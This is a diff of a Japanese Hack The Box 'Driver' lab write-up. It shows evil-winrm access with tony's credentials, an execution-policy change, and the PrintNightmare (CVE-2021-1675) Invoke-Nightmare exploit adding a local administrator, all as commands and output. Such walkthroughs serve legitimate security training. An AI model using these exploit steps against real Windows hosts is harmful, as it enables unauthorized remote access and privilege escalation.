@@ -198,7 +198,7 @@ SMB1 disabled -- no workgroup available
 
 [ここ](https://github.com/evilcel3ri/yaCTFpl/blob/aleph/manual.md#port-5985)をみると、Port 5985が空いていると攻撃できるみたい。
 
-```text
+```bash
 ┌──(kali㉿kali)-[~/htb/driver]
 └─$ nmap -p 5985 driver.htb                                                                             130 ⨯
 Starting Nmap 7.91 ( https://nmap.org ) at 2022-02-06 07:04 EST
@@ -212,7 +212,7 @@ PORT     STATE SERVICE
 [evil-winrm](https://github.com/Hackplayers/evil-winrm)を使ってみる。
 WS-Management Protocolで実装されていてるWinRM (Windows Remote Management)を悪用してShellを取ることができた。
 
-```text
+```bash
 ┌──(kali㉿kali)-[~/htb/driver/evil-winrm]
 └─$ evil-winrm -i driver.htb -p liltony -u tony                                                           1 ⨯
 
@@ -236,7 +236,7 @@ Info: Establishing connection to remote endpoint
 
 権限昇格するための
 kali上にWinPEASをダウンロードしてきて、HTTPサーバを立てる。
-```text
+```bash
 $ ls
 winPEASx64.exe
 $ python3 -m http.server 8080
@@ -293,7 +293,7 @@ wgetの代わりに、``` Invoke-WebRequest```を使った。
 
 kaliにCVE-2021-1675 のPSスクリプトをダウンロードしてきて、
 box側にアップロードする。
-```
+```bash
 lqq(kali? kali)-[~/htb/driver/evil-winrm]
 mq$ git clone https://github.com/calebstewart/CVE-2021-1675                                                                                                                                                                            129 ?
 Cloning into 'CVE-2021-1675'...
@@ -314,7 +314,9 @@ mq$ mv CVE-2021-1675 invoke-nightmare
 
 実行ポリシーにより、スクリプトのインポートを拒否されたが、
 URL先の説明をもとに、実行ポリシーを変更することで、実行できた。
-```
+
+あとは、スクリプトを実行して、管理者権限のユーザーを新規作成する。
+```text
 *Evil-WinRM* PS C:\Users\tony\Documents> Import-Module ./CVE-2021-1675.ps1
 File C:\Users\tony\Documents\CVE-2021-1675.ps1 cannot be loaded because running scripts is disabled on this system. For more information, see about_Execution_Policies at http://go.microsoft.com/fwlink/?LinkID=135170.
 At line:1 char:1
@@ -328,8 +330,18 @@ Restricted
 *Evil-WinRM* PS C:\Users\tony\Documents> Set-ExecutionPolicy -Scope CurrentUser Unrestricted
 *Evil-WinRM* PS C:\Users\tony\Documents> Get-ExecutionPolicy
 Unrestricted
+
+*Evil-WinRM* PS C:\Users\tony\Documents> Import-Module ./CVE-2021-1675.ps1
+*Evil-WinRM* PS C:\Users\tony\Documents> Invoke-Nightmare -NewUser "user1" -NewPassword "pass1"
+[+] created payload at C:\Users\tony\AppData\Local\Temp\nightmare.dll
+[+] using pDriverPath = "C:\Windows\System32\DriverStore\FileRepository\ntprint.inf_amd64_f66d9eed7e835e97\Amd64\mxdwdrv.dll"
+[+] added user user1 as local administrator
+[+] deleting payload from C:\Users\tony\AppData\Local\Temp\nightmare.dll
 ```
 
-### viの権限昇格
-[viの権限昇格を紹介しているサイト](https://gtfobins.github.io/gtfobins/vi/#sudo)がのっていて、それを実行すると良かった。
-[GTFOBins](https://gtfobins.github.io/)というLinuxコマンドの権限バイパスをする手法がまとまっていた。
+新規作成したusr1/pass1にログインすることで、権限昇格できた。
+
+```bash
+lqq(kali? kali)-[~/htb/driver/evil-winrm]
+mq$ evil-winrm -i driver.htb -u user1 -p pass1
+```
